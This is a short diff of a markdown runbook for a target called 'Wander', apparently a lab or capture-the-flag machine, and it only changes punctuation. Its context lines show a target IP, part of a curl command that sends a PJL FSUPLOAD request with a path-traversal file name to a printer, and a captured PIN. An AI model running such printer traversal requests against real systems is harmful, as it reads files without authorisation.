@@ -1,4 +1,4 @@
-# Wander — Runbook
+# Wander :  Runbook
 
 ## Target
 - Host: 154.57.164.83
@@ -49,4 +49,4 @@ curl -s -X POST --data-urlencode 'pjl=@PJL FSUPLOAD FORMAT:BINARY NAME="0:/../..
 - PIN (HOLDKEY): `8214`
 
 ## Cleanup
-None required — read-only exploitation.
+None required :  read-only exploitation.
